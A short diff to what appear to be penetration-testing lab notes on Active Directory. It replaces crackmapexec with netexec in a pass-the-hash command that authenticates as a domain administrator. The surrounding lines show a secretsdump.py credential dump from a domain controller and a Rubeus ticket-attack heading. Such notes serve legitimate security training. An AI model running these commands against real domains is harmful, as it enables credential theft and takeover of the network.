@@ -115,7 +115,7 @@ secretsdump.py -just-dc-user INLANEFREIGHT/administrator -k -no-pass ACADEMY-EA-
 
 ### Authenticate as Administrator using PtH
 ```bash
-crackmapexec smb [dc-ip] -u administrator -H [NT-hash]
+netexec smb [dc-ip] -u administrator -H [NT-hash]
 ```
 
 ### ALTERNATIVE - TGT request and PtT attack with [[Rubeus]]
